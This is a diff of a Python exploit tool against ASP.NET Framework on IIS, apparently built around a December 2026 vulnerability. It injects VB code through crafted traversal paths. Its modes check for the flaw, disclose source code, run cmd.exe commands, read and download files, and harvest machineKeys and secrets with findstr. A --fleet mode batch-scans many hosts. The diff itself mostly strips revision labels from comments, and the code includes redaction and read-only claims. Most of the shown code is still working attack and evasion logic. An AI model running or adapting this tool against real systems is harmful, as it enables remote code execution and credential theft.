@@ -1538,18 +1534,18 @@ def download_once(target, name, remote, timeout, insecure, retries, backoff,
 
 
 # --------------------------------------------------------------------------- #
-# --check : non-weaponized verdict + response attribution                     #
+# --check : non-weaponized verdict + response attribution #
 # --------------------------------------------------------------------------- #
 def check_verdict(status, found):
     """Map one marker-mode response to (verdict, note).
 
     Attribution is modelled on the public dinosn PoC's outcome table, reworded:
-      400  rejected at http.sys / WAF (segment over budget / bad name / traversal
+      400 rejected at http.sys / WAF (segment over budget / bad name / traversal
            blocked) -- the request never reached ASP.NET
-      403  WAF / request-filtering block
-      404  path or name not found (wrong WinSxS, patched, or not a VB-ASP.NET page)
-      500  the page compiled but the injected code threw (often wrong file/host)
-      NR   no response / timeout -> load balancer or sandbox dropped the request
+      403 WAF / request-filtering block
+      404 path or name not found (wrong WinSxS, patched, or not a VB-ASP.NET page)
+      500 the page compiled but the injected code threw (often wrong file/host)
+      NR no response / timeout -> load balancer or sandbox dropped the request
     """
     if found:
         return "VULNERABLE", "marker present: injected VB compiled and executed on the server"
@@ -1586,7 +1582,7 @@ def parse_dots_values(raw=None):
     """Repeatable / comma-list '--dots' value -> ordered list of positive ints.
 
     Accepts None (-> [8]), int, '8,12,16', ['8,12','16'], [8,12,16]; repeated
-    entries are kept, order preserved. Default is [8], i.e. Rev-3 behavior."""
+    entries are kept, order preserved. Default is [8], i.e. behavior."""
     if raw is None:
         return [8]
     if raw == []:
@@ -1609,7 +1605,7 @@ def parse_dots_values(raw=None):
 def dots_values(args):
     """Traversal depths ('...' counts) requested for this run; default [8].
 
-    Rev 5 staged profiles: --triage pins the run to depth 8 ONLY (escalation is
+    staged profiles: --triage pins the run to depth 8 ONLY (escalation is
     an explicit operator re-run with --exhaustive / --dots); --exhaustive is
     exactly the old `--dots 8,12,16`. An explicit --dots always wins its own
     value and cannot be combined with the staged flags (parser-enforced)."""
@@ -1648,7 +1644,7 @@ def _response_header(head, name):
 def response_in_scope(head):
     """True when a response fingerprints IIS / ASP.NET Framework.
 
-    Scope signals (per Rev 4): Server, X-Powered-By, X-AspNet-Version.
+    Scope signals (): Server, X-Powered-By, X-AspNet-Version.
     A marker hit is independently in-scope; this helper only reads headers."""
     server = _response_header(head, "Server").lower()
     powered_by = _response_header(head, "X-Powered-By").lower()
@@ -1670,9 +1666,9 @@ def response_in_scope(head):
 def target_names(args, target=None):
     """WinSxS name list for a run: honours --simple/--file/--winsxs/--no-cache/--arch.
 
-    Rev 5 ordering pipeline (winner-first cache behavior unchanged):
-      explicit --winsxs  -> operator's list verbatim (overrides ALL ordering)
-      otherwise          -> cached winner first (order_names)
+    ordering pipeline (winner-first cache behavior unchanged):
+      explicit --winsxs -> operator's list verbatim (overrides ALL ordering)
+      otherwise -> cached winner first (order_names)
                           -> drop names already hard-missed at every requested
                              depth for this (scheme, vhost) (negative cache)
                           -> CARRIER_PRIORITY first (base-rate ordering)
@@ -1718,7 +1714,7 @@ def _rand_uniq(args):
 
 
 def universal_pad(args):
-    """Effective length of the 's' pad segment in the universal path (Rev 6).
+    """Effective length of the 's' pad segment in the universal path .
     --pad N sets it directly (0 = omit the segment); --pad-auto / --webroot-len N
     scale it from the physical webroot length instead of the fixed 42:
 
@@ -1728,7 +1724,7 @@ def universal_pad(args):
     webroot char consumes one char of the 260-char IsSuspiciousPhysicalPath
     budget and the pad -- the only free-length component -- shrinks 1:1; an
     18-char C:\\inetpub\\wwwroot needs the full 42, Exchange's ~74-char
-    /owa/auth webroot needs none). Default: 42, the known-good Rev-1..5 value,
+    /owa/auth webroot needs none). Default: 42, the known-good earlier value,
     so the default request bytes are unchanged."""
     if getattr(args, "pad_auto", False):
         return max(0, DEFAULT_PAD - (int(args.webroot_len) - DEFAULT_WEBROOT_LEN))
@@ -1738,10 +1734,10 @@ def universal_pad(args):
 
 
 def universal_kwargs(args):
-    """(pad, split, seg_max) for path_universal from parsed CLI args (Rev 6).
+    """(pad, split, seg_max) for path_universal from parsed CLI args .
     With defaults (no --pad/--pad-auto/--split/--split-chars) this returns
     (42, False, 240), which path_universal maps to the unchanged single-segment
-    Rev-1..5 request bytes."""
+    earlier request bytes."""
     split = bool(getattr(args, "split", False) or getattr(args, "split_chars", None))
     seg_max = int(getattr(args, "split_chars", None) or SPLIT_SEG_MAX)
     return universal_pad(args), split, seg_max
@@ -1751,14 +1747,14 @@ def run_check(args):
     """--check: send the harmless marker (never a command), print one attributed
     line, and return 0/1 (1 = VULNERABLE). --json adds a JSON object.
 
-    Rev 4: sweep carriers × every requested traversal depth (--dots repeatable /
+    sweep carriers × every requested traversal depth (--dots repeatable /
     comma-list; default [8]); stop at the first marker. Verdict is trichotomy:
-      VULNERABLE   marker produced
-      IN_SCOPE     IIS/ASP.NET fingerprint but no carrier×depth marker; NOT proven
+      VULNERABLE marker produced
+      IN_SCOPE IIS/ASP.NET fingerprint but no carrier×depth marker; NOT proven
                    patched (corpus miss / depth / webroot issue possible)
-      NOT VULNERABLE  no marker and no IIS/ASP.NET fingerprint (or other miss)
+      NOT VULNERABLE no marker and no IIS/ASP.NET fingerprint (or other miss)
     Additive outputs: `in_scope` bool; winning `depth`; old fields unchanged.
-    Rev 8: a non-marker verdict additionally carries corpus-coverage awareness
+    a non-marker verdict additionally carries corpus-coverage awareness
     -- the Server banner (or --iis-version) is mapped to the required netfx-
     2.0/3.5 carrier, the note gains a CORPUS-GAP sentence when that
     generation has no held carrier (the result is VACUOUS for the
@@ -1768,15 +1764,15 @@ def run_check(args):
     depths = dots_values(args)
     attempts = 1 if args.nonce else max(1, args.attempts)
     host_header = getattr(args, "host_header", None)
-    pad, split, seg_max = universal_kwargs(args)   # Rev 6 delivery knobs
+    pad, split, seg_max = universal_kwargs(args) # delivery knobs
     miss_map = {} if args.no_cache else miss_map_for(args.target, host_header)
     triage_winner = profile_for(args.target).get("winsxs")
     result = None
     scope_seen = False
-    server_seen = ""                     # Rev 8: Server banner for the coverage note
+    server_seen = "" # Server banner for the coverage note
     done = False
     for name in names:
-        # Rev 5 negative cache: a name whose every requested depth is already a
+        # negative cache: a name whose every requested depth is already a
         # recorded hard miss for this (scheme, vhost) is never re-probed.
         if (name and name != triage_winner and depths
                 and set(depths) <= missed_depths(miss_map, name)):
@@ -1829,7 +1825,7 @@ def run_check(args):
                     break
                 if args.delay:
                     time.sleep(args.delay)
-            # Rev 5: a depth that ended on a hard 4xx miss is recorded per
+            # a depth that ended on a hard 4xx miss is recorded per
             # carrier (soft fails are transient and never cached).
             if not done and status is not None and miss_status(status):
                 hard_depths.add(dots)
@@ -1876,7 +1872,7 @@ def run_check(args):
         note += escalate
         result["note"] = note
 
-    # Rev 8 corpus coverage: a non-marker verdict must distinguish
+    # corpus coverage: a non-marker verdict must distinguish
     # tested-and-negative from could-not-have-found-it. Read the Server banner
     # (or an explicit --iis-version), map the generation to its required
     # netfx- 2.0/3.5 carrier and annotate when no carrier for that generation
@@ -1926,7 +1922,7 @@ def run_check(args):
 
 
 # --------------------------------------------------------------------------- #
-# --disclose : READ-ONLY source-code disclosure (Searchlight second-order #1)  #
+# --disclose : READ-ONLY source-code disclosure (Searchlight second-order #1) #
 # --------------------------------------------------------------------------- #
 def path_disclose(remote):
     """The exact request shape from the Searchlight writeup (verbatim), generalised
@@ -1995,7 +1991,7 @@ def run_disclose(args):
 
 
 # --------------------------------------------------------------------------- #
-# --exec / --exec-split : two-request stable command execution                 #
+# --exec / --exec-split : two-request stable command execution #
 # --------------------------------------------------------------------------- #
 def _spawn_exec(args, name, spawn_args):
     """Request 1: spawn `cmd.exe` with `spawn_args` (the full argument string,
@@ -2005,7 +2001,7 @@ def _spawn_exec(args, name, spawn_args):
     A dropped / no-response spawn is normal (the process still runs), so the status
     line is returned for logging only."""
     nonce = uuid.uuid4().hex[:8]
-    pad, split, seg_max = universal_kwargs(args)   # Rev 6 delivery knobs
+    pad, split, seg_max = universal_kwargs(args) # delivery knobs
     if args.query_cmd:
         body = _body_query_proc(nonce)
         path = path_universal(name, body, _rand_uniq(args), target_rel=args.target_rel,
@@ -2034,7 +2030,7 @@ def _read_file(args, name, remote):
     Returns (status, text) where text is None when the marker was absent."""
     nonce = uuid.uuid4().hex[:8]
     body = build_body_read(nonce)
-    pad, split, seg_max = universal_kwargs(args)   # Rev 6 delivery knobs
+    pad, split, seg_max = universal_kwargs(args) # delivery knobs
     path = path_universal(name, body, _rand_uniq(args), target_rel=args.target_rel,
                           base_path=args.base_path, dots=first_dots(args),
                           pad=pad, split=split, seg_max=seg_max)
@@ -2134,7 +2130,7 @@ def run_exec_sidestep(args, split=False):
     command is embedded in the request path, so it must avoid _SIDESTEP_UNSAFE; an
     unsafe command transparently falls back to the two-request path.
 
-    NB (report Rev 3): this achieves the *goal* (no two-request split) by keeping the
+    NB: this achieves the *goal* (no two-request split) by keeping the
     injected VB under the http.sys UrlSegmentMaxLength budget. The Searchlight
     `maxUrlLength` sidestep (/x:y/probe.ashx/?\\..\\..\\..) was tested live and does
     NOT lift that kernel limit (400 Microsoft-HTTPAPI/2.0); see the report evidence.
@@ -2146,7 +2142,7 @@ def run_exec_sidestep(args, split=False):
         print("note: --sidestep falling back to the two-request path (%s)" % bad)
         return run_exec_split(args) if split else run_exec(args)
     label = "SIDESTEP-SPLIT" if split else "SIDESTEP"
-    pad, split_kw, seg_max = universal_kwargs(args)   # Rev 6 delivery knobs
+    pad, split_kw, seg_max = universal_kwargs(args) # delivery knobs
     for name in target_names(args):
         nonce = args.nonce or uuid.uuid4().hex[:8]
         body = build_body_sidestep(nonce, cmd)
@@ -2195,7 +2191,7 @@ def run_exec_sidestep(args, split=False):
 
 
 # --------------------------------------------------------------------------- #
-# --patch-check : is the Dec-2026 .NET Framework fix on disk?                 #
+# --patch-check : is the Dec-2026 .NET Framework fix on disk? #
 # --------------------------------------------------------------------------- #
 def versions_in(text):
     """Every dotted-quad FileVersion in `text`, highest first (deduplicated)."""
@@ -2211,11 +2207,11 @@ def versions_in(text):
 def patch_verdict(version):
     """(verdict, branch, note) for a System.Web.dll FileVersion tuple, using the
     KISA/KrCERT (nttId 73307) fixed-build matrix plus the MSRC-SUG Win11-26H2 row:
-      2.0.50727.x  -> .NET 3.5   fixed 2.0.50727.8990 (also .9077 / .9192)
-      4.7.x        -> 4.7/4.7.1/4.7.2  fixed 4.7.4152.0
-      4.8.0.x      -> 4.8         fixed 4.8.4813.0
-      4.8.1.x      -> 4.8.1       fixed 4.8.9366.0
-      4.8.10011.x  -> 4.8.10011   fixed 4.8.10011.0 (Win11 26H2 / KB5137299)
+      2.0.50727.x -> .NET 3.5 fixed 2.0.50727.8990 (also .9077 / .9192)
+      4.7.x -> 4.7/4.7.1/4.7.2 fixed 4.7.4152.0
+      4.8.0.x -> 4.8 fixed 4.8.4813.0
+      4.8.1.x -> 4.8.1 fixed 4.8.9366.0
+      4.8.10011.x -> 4.8.10011 fixed 4.8.10011.0 (Win11 26H2 / KB5137299)
     A branch the matrix does not list (e.g. 4.6.2) has no known fixed build ->
     UNKNOWN, with a note that it still runs the vulnerable pipeline. The fix ships
     new builds, so a build below its branch's fixed build is UNPATCHED."""
@@ -2295,7 +2291,7 @@ def run_patch_check(args):
 
 
 # --------------------------------------------------------------------------- #
-# --harvest keys/secrets/all : read-only post-RCE impact demonstration        #
+# --harvest keys/secrets/all : read-only post-RCE impact demonstration #
 # --------------------------------------------------------------------------- #
 # Why this mode exists (public threat reporting, December 2026): the ITW campaign
 # moved to post-exploitation value
@@ -2306,33 +2302,33 @@ def run_patch_check(args):
 # likely" be reused post-patch; the observed sweep command is a read-only
 # findstr over the webroot. Demonstrating the SAME read-only result on a host
 # we own is the highest-value thing this PoC can do: an AutoGenerate finding
-# changes the client remediation from "patch" to "patch + regenerate keys".
+# changes remediation from "patch" to "patch + regenerate keys".
 #
 # Hard rules, enforced here:
-#   * READ-ONLY on the host: `dir /s /b` + `findstr` only. The only writes are
-#     this mode's own two temp files (harvest_out prefix, default
-#     C:\Windows\Temp\nrs_hv_ -> nrs_hv_o.txt / nrs_hv_e.txt), through the same
-#     two-request exec-split machinery as --exec-split (spawn + read-back).
-#   * KEY MATERIAL AND PASSWORDS ARE NEVER PRINTED. findstr context lines are
-#     redacted CLIENT-side before any output (attr=... / URL creds / >=20-hex
-#     runs); machineKey values are reduced to a MODE token + algorithms.
-#   * The injected VB body is the short Process.Start (proc) form, so the
-#     http.sys segment budget (SEG_BUDGET=252 decoded chars) is respected
-#     automatically; the command rides the Y header (or ?q= with --query-cmd),
-#     which has no segment limit.
+# * READ-ONLY on the host: `dir /s /b` + `findstr` only. The only writes are
+# this mode's own two temp files (harvest_out prefix, default
+# C:\Windows\Temp\nrs_hv_ -> nrs_hv_o.txt / nrs_hv_e.txt), through the same
+# two-request exec-split machinery as --exec-split (spawn + read-back).
+# * KEY MATERIAL AND PASSWORDS ARE NEVER PRINTED. findstr context lines are
+# redacted CLIENT-side before any output (attr=... / URL creds / >=20-hex
+# runs); machineKey values are reduced to a MODE token + algorithms.
+# * The injected VB body is the short Process.Start (proc) form, so the
+# http.sys segment budget (SEG_BUDGET=252 decoded chars) is respected
+# automatically; the command rides the Y header (or ?q= with --query-cmd),
+# which has no segment limit.
 HARVEST_OUT_DEFAULT = "C:\\Windows\\Temp\\nrs_hv_"
 HARVEST_ROOTS_DEFAULT = "C:\\inetpub"
-HARVEST_NAMES_DEFAULT = 6          # like --patch-names: cap carriers tried
-# Rev 8: the PARSE INPUT is never capped. The Rev-7 budget
+HARVEST_NAMES_DEFAULT = 6 # like --patch-names: cap carriers tried
+# the PARSE INPUT is never capped. The budget
 # (HARVEST_PARSE_MAXLINES=400) truncated the raw stream BEFORE parsing, so
 # files=N was a function of the line budget, not of the matches (on
 # a reference host the capped parse reported files=3 from a stdout holding 91
 # findstr-matched files, 71 of them with readable secret-class lines). The
 # only caps left are per-REPORTING, and hitting either sets truncated=true
 # in the verdict so a partial report is never mistaken for a clean one:
-HARVEST_CTX_MAXLINES = 1           # redacted context lines kept per file
-HARVEST_CTX_CHARS = 160             # chars per printed context line
-HARVEST_MARK = "===NRS-MK==="     # stdout section separator inside the keys cmd
+HARVEST_CTX_MAXLINES = 1 # redacted context lines kept per file
+HARVEST_CTX_CHARS = 160 # chars per printed context line
+HARVEST_MARK = "===NRS-MK===" # stdout section separator inside the keys cmd
 # The ITW secret-search terms (Huntress Update #3 command analysis, verbatim
 # set minus the cloud-metadata names that only make sense on cloud hosts;
 # DATABASE_URL/API_KEY are the task's requested additions).
@@ -2442,7 +2438,7 @@ def _harvest_keys_parse(text):
     unless a machine-level or directory-parent config carries an explicit key
     (then INHERITED-EXPLICIT, so the remediation verdict stays honest).
 
-    Rev 8: the WHOLE stream is parsed (the Rev-7 400-line budget could drop
+    the WHOLE stream is parsed (the 400-line budget could drop
     a machineKey past the budget and misreport its app as AUTO-INHERITED).
     Returns (rows, scanned_lines, truncated): scanned_lines is the size of the
     parse input (never capped); truncated stays False in keys mode -- one
@@ -2462,7 +2458,7 @@ def _harvest_keys_parse(text):
     for line in tail.splitlines():
         m = _FINDSTR_LINE_RE.match(line.strip())
         if not m or "\\" not in m.group(1):
-            continue                      # junk fragment / no path: not a file
+            continue # junk fragment / no path: not a file
         parsed = _parse_machine_key_line(m.group(3))
         if parsed and m.group(1) not in mk:
             mk[m.group(1)] = parsed
@@ -2509,7 +2505,7 @@ def _harvest_secrets_parse(text):
     kept only when the matched line is readable text -- binary noise lines are
     dropped client-side so the report stays a report, not a hexdump).
 
-    Rev 8: the WHOLE stream is parsed -- the Rev-7 400-line budget made
+    the WHOLE stream is parsed -- the 400-line budget made
     files=N a function of the line budget, not of the matches. Returns
     (hits, scanned_lines, truncated). The only caps are per-REPORTING and
     both set truncated: at most HARVEST_CTX_MAXLINES context lines are kept
@@ -2527,7 +2523,7 @@ def _harvest_secrets_parse(text):
         if m:
             path, content = m.group(1), m.group(3)
             if "\\" not in path:
-                continue                  # binary-junk fragment, not a file path
+                continue # binary-junk fragment, not a file path
         elif re.match(r"^[A-Za-z]:\\.*$", line.strip()):
             path, content = line.strip(), ""
         else:
@@ -2536,7 +2532,7 @@ def _harvest_secrets_parse(text):
             by_file[path] = {"classes": set(), "context": "", "ctx_lines": 0}
             order.append(path)
         if not content or _printable_ratio(content) < 0.8:
-            continue                      # binary noise line: no class, no context
+            continue # binary noise line: no class, no context
         low = content.lower()
         classes = [t for t in SECRET_TERMS if t.lower() in low]
         by_file[path]["classes"].update(classes)
@@ -2547,15 +2543,15 @@ def _harvest_secrets_parse(text):
             ctx = _redact_line(content)
             ctx = re.sub(r"\s+", " ", ctx).strip()
             if len(ctx) > HARVEST_CTX_CHARS:
-                truncated = True        # the per-line char cap cut this context
+                truncated = True # the per-line char cap cut this context
             entry["context"] = ctx[:HARVEST_CTX_CHARS]
             entry["ctx_lines"] += 1
         else:
-            truncated = True            # more matching lines than we print here
+            truncated = True # more matching lines than we print here
     hits = []
     for p in order:
         if not by_file[p]["classes"]:
-            continue                      # only binary-noise lines matched: skip
+            continue # only binary-noise lines matched: skip
         hits.append((p, sorted(by_file[p]["classes"]), by_file[p]["context"]))
     return hits, scanned_lines, truncated
 
@@ -2605,8 +2601,7 @@ def _harvest_keys(args, cmd):
         print("----------------------------------------------")
     if out is None and err is not None:
         # The exec ran (the stderr file was readable) but the stdout read-back
-        # failed -- the classic LB/backend transient 500 (see report Rev-4
-        # 8.8.1), not an empty result. Never report "no web.config" for that.
+        # failed -- a known load-balancer/backend transient, not an empty result. Never report "no web.config" for that.
         note = ("exec ran but the stdout read-back failed (only stderr was readable: "
                 "transient 500 / file lock); re-run, or --read %so.txt directly"
                 % args.harvest_out)
@@ -2713,7 +2708,7 @@ def run_harvest_impact(args):
 
 
 # --------------------------------------------------------------------------- #
-# --fleet : paced, resumable batch marker check                               #
+# --fleet : paced, resumable batch marker check #
 # --------------------------------------------------------------------------- #
 def _resolve_base(host, connect_timeout):
     if "://" in host:
@@ -2735,16 +2730,16 @@ def _fleet_one(host, args):
 
 
 def _fleet_one_ex(host, args):
-    """Rev 4 internal: _fleet_one + (winning_depth, in_scope); no TSV changes.
+    """internal: _fleet_one + (winning_depth, in_scope); no TSV changes.
 
     Sweep carriers × every requested traversal depth (args.dots repeatable /
     comma-list; default [8]); stop at first marker. Result prefixes are additive:
-      MARKER:<x>   hit (existing)
+      MARKER:<x> hit (existing)
       IN_SCOPE:<c> in-scope IIS/ASP.NET but no carrier×depth marker; not proven
                    patched (corpus miss / depth / webroot issue possible)
-      NOT:<c>      no marker, no in-scope fingerprint (existing; ERR / NR preserved)
-      NOT:ERR      transport error with no marker
-      NOT:NR       no response with no marker
+      NOT:<c> no marker, no in-scope fingerprint (existing; ERR / NR preserved)
+      NOT:ERR transport error with no marker
+      NOT:NR no response with no marker
     `winning_depth` is set only on MARKER; `in_scope` when IIS/ASP.NET headers
     were fingerprinted or a marker was produced."""
     scheme = "-"
@@ -2759,7 +2754,7 @@ def _fleet_one_ex(host, args):
     miss_map = {} if args.no_cache else miss_map_for(base, host_header)
     triage_winner = profile_for(base).get("winsxs")
     for name in target_names(args, base):
-        # Rev 5 negative cache: never re-probe a fully-covered hard miss.
+        # negative cache: never re-probe a fully-covered hard miss.
         if (name and name != triage_winner and depths
                 and set(depths) <= missed_depths(miss_map, name)):
             _stat_inc("cached_miss_skipped")
@@ -2799,7 +2794,7 @@ def _fleet_one_ex(host, args):
                 last_status = status
             if args.delay:
                 time.sleep(args.delay)
-        # Rev 5: cache the carrier's hard misses (4xx only) for later runs.
+        # cache the carrier's hard misses (4xx only) for later runs.
         if not args.no_cache and name and hard_depths:
             record_miss(base, name, last_status, hard_depths, host_header)
     mm = re.search(r"\b([1-5]\d{2})\b", last or "")
@@ -2838,7 +2833,7 @@ def run_fleet(args):
             result = row[4]
             in_scope = bool(details[7]) or result.startswith("MARKER") or result.startswith("IN_SCOPE")
             with lock:
-                out.write("\t".join(row[:5]) + "\n")   # TSV columns unchanged
+                out.write("\t".join(row[:5]) + "\n") # TSV columns unchanged
             if result.startswith("MARKER"):
                 if not args.no_cache and details[5]:
                     save_profile(row[0], scheme=row[1], winsxs=details[5], marker=result)
@@ -2929,7 +2924,7 @@ def main():
                         metavar="NAME",
                         help="known app webroot, implying --pad-auto --webroot-len: "
                              "default = C:\\inetpub\\wwwroot (18, the only "
-                             "LIVE-CALIBRATED length: the Rev-6 pad bisection proved "
+                             "LIVE-CALIBRATED length: the pad bisection proved "
                              "pad 42 there); owa = Exchange "
                              "C:\\Program Files\\...\\owa\\auth (74, exact count, "
                              "matches the Searchlight ~74); rdweb = "
@@ -3076,7 +3071,7 @@ def main():
     parser.add_argument("--check", action="store_true",
                         help="marker-only verdict + response attribution + corpus-coverage "
                              "annotation (one line; --json for JSON, the coverage object rides "
-                             "as \"coverage\"). Never weaponized: sends no command. Rev 8: when "
+                             "as \"coverage\"). Never weaponized: sends no command. when "
                              "the target's IIS generation has no held netfx- 2.0/3.5 carrier, the "
                              "verdict note gains a CORPUS-GAP sentence (a non-marker result "
                              "there is VACUOUS, not tested-and-negative); coverage=unknown when "
@@ -3119,7 +3114,7 @@ def main():
                              "(no two-request spawn+read-back) by injecting a compact "
                              "Shell(...,Wait=True) body that writes %%TEMP%%\\o and reflects it in "
                              "the same response. The Searchlight maxUrlLength sidestep does NOT "
-                             "lift the http.sys segment cap (see report Rev 3); this instead keeps "
+                             "lift the http.sys segment cap; this instead keeps "
                              "the payload under that cap. Command is embedded in the path")
     parser.add_argument("--patch-check", action="store_true",
                         help="read the on-disk System.Web.dll FileVersion (via the exec path) and "
@@ -3199,7 +3194,7 @@ def main():
     if args.nonce is not None and not re.fullmatch(r"[0-9a-f]{8}", args.nonce):
         parser.error("--nonce must be 8 lowercase hex digits")
 
-    # Rev 8 --iis-version: an operator-stated generation (banner absent), or a
+    # --iis-version: an operator-stated generation (banner absent), or a
     # single-row detail request for --coverage. Normalized to 'IIS/<token>' so
     # iis_from_server() extracts it; an unmapped token is allowed and reports
     # coverage=unknown at run time (never guessed, never refused silently).
@@ -3228,7 +3223,7 @@ def main():
     if args.tag is not None and not re.fullmatch(r"[0-9A-Za-z._-]{1,40}", args.tag):
         parser.error("--tag must be 1-40 chars of [0-9A-Za-z._-]")
 
-    # Rev 7 --webroot-preset: a known app webroot implies the auto pad; it is
+    # --webroot-preset: a known app webroot implies the auto pad; it is
     # the operator-friendly spelling of --pad-auto --webroot-len N.
     if args.webroot_preset:
         if args.webroot_len is not None:
@@ -3240,11 +3235,11 @@ def main():
                          "with an explicit --pad")
         args.webroot_len = WEBROOT_PRESETS[args.webroot_preset][0]
 
-    # Rev 6 delivery-knob validation (pad scaling + multi-segment split).
+    # delivery-knob validation (pad scaling + multi-segment split).
     if args.webroot_len is not None:
         if args.webroot_len < 0:
             parser.error("--webroot-len must be >= 0")
-        args.pad_auto = True          # --webroot-len implies the auto pad
+        args.pad_auto = True # --webroot-len implies the auto pad
     if args.pad_auto and args.webroot_len is None:
         parser.error("--pad-auto needs --webroot-len N (the physical webroot length, e.g. "
                      "18 for C:\\inetpub\\wwwroot, ~74 for Exchange /owa/auth)")
@@ -3261,7 +3256,7 @@ def main():
         parser.error("--split applies to the universal chain (the --simple known-page form "
                      "has no multi-segment variant)")
 
-    # Rev 7 --page-lang guard: the Gadget-C "existing page" precondition.
+    # --page-lang guard: the Gadget-C "existing page" precondition.
     if args.page_lang == "c#":
         parser.error("--page-lang c#: a C#-declared page (e.g. OWA logon.aspx) is NOT a "
                      "valid Gadget-C target -- the injected U+2028/U+201C statements are "
@@ -3274,7 +3269,7 @@ def main():
 
     # Standalone batch / verdict / two-request modes, each exits on its own.
     if args.coverage:
-        # Rev 8: offline corpus-coverage report -- contacts nothing, so it must
+        # offline corpus-coverage report -- contacts nothing, so it must
         # not be combinable with anything that would (or that needs --target).
         if (args.target or args.fleet or args.check or args.cmd or args.callback
                 or args.read or args.native or args.download or args.disclose
@@ -3368,7 +3363,7 @@ def main():
     names = target_names(args)
 
     if args.download:
-        tries = max(1, args.attempts) + 3        # ride out load-balancer 404/5xx flips
+        tries = max(1, args.attempts) + 3 # ride out load-balancer 404/5xx flips
         for name in names:
             for _ in range(tries):
                 data, status = download_once(args.target, name, args.download, args.timeout,
@@ -3393,7 +3388,7 @@ def main():
     elif args.native:
         mode = "native:" + args.native
     attempts = 1 if (args.dry_run or args.nonce) else max(1, args.attempts)
-    pad, split, seg_max = universal_kwargs(args)   # Rev 6 delivery knobs
+    pad, split, seg_max = universal_kwargs(args) # delivery knobs
     if split and not args.dry_run:
         body_probe = make_body("deadbeef")
         segs = split_body_segments(body_probe, seg_max)
@@ -3441,11 +3436,11 @@ def main():
                 print("probe %s: %s" % (args.path, "REACHABLE" if reachable
                                         else "no marker (closed/filtered)"))
             if vulnerable or not is_soft_fail(status):
-                break                       # hit, or a hard miss -> next name
+                break # hit, or a hard miss -> next name
             if args.delay:
                 time.sleep(args.delay)
         if not vulnerable and not args.no_cache and name and status and miss_status(status):
-            # Rev 5 negative cache: remember this carrier's hard 4xx miss at the
+            # negative cache: remember this carrier's hard 4xx miss at the
             # depth this loop runs (soft fails / 200-no-marker are never cached).
             record_miss(args.target, name, status, [first_dots(args)], args.host_header)
         if vulnerable:
